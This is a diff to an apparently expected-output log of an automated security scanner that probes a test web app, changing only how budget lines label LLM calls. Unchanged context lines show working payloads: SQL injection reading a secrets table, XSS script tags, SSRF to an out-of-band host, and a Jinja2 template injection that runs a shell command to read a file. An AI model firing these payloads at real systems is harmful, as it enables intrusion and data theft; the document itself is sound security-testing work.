@@ -9,7 +9,7 @@
 \e[90m   1:35\e[0m  \e[2mattack  \e[0m  submitted      injection   Possible SQL injection in GET /search id parameter  \e[2mGET /search?id=0%20UNION%20SELECT%20value%20FROM%20secrets--\e[0m
 \e[90m   1:48\e[0m  \e[2mattack  \e[0m  submitted      xss         Reflected XSS in GET /reflect q parameter  \e[2mGET /reflect?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E\e[0m
 \e[90m   1:56\e[0m  \e[2mattack  \e[0m  submitted      xss         Stored XSS: /submit message rendered unescaped on /inbox  \e[2mPOST /submit\e[0m
-\e[90m   2:00\e[0m  \e[2mattack  \e[0m  \e[2mbudget       \e[0m  $0.0244 of $2.00  calls 14  tokens 109812 in, 4121 out
+\e[90m   2:00\e[0m  \e[2mattack  \e[0m  \e[2mbudget       \e[0m  $0.0244 of $2.00  LLM calls 14  tokens 109812 in, 4121 out
 \e[90m   2:07\e[0m  \e[2mattack  \e[0m  submitted      ssrf        Server-side request forgery in GET /fetch url parameter  \e[2mGET /fetch?url=http%3A%2F%2Fzt-oob%3A8080%2Ft-8c41d2\e[0m
 \e[90m   2:18\e[0m  \e[2mattack  \e[0m  submitted      authz       IDOR: GET /api/notes/<id> returns any user's note without an ownership check  \e[2mGET /api/notes/1\e[0m
 \e[90m   2:29\e[0m  \e[2mattack  \e[0m  submitted      ssti        Jinja2 SSTI in GET /render name parameter reads files  \e[2mGET /render?name=%7B%7Bcycler.__init__.__globals__.os.popen(%27cat%20%2Ftmp%2Fzt_ssti_flag.txt%27).read()%7D%7D\e[0m
@@ -28,4 +28,4 @@
 \e[90m   3:31\e[0m  \e[2mteardown\e[0m  complete       \e[90m7.3s   \e[0m
 \e[90m   3:31\e[0m  \e[2mreport  \e[0m  started
 \e[90m   3:31\e[0m  \e[2mreport  \e[0m  complete       \e[90m0.2s   \e[0m
-\e[90m       \e[0m  \e[2m        \e[0m  \e[2mbudget       \e[0m  final  $0.0359 of $2.00  calls 22  tokens 161639 in, 5973 out
+\e[90m       \e[0m  \e[2m        \e[0m  \e[2mbudget       \e[0m  final  $0.0359 of $2.00  LLM calls 22  tokens 161639 in, 5973 out
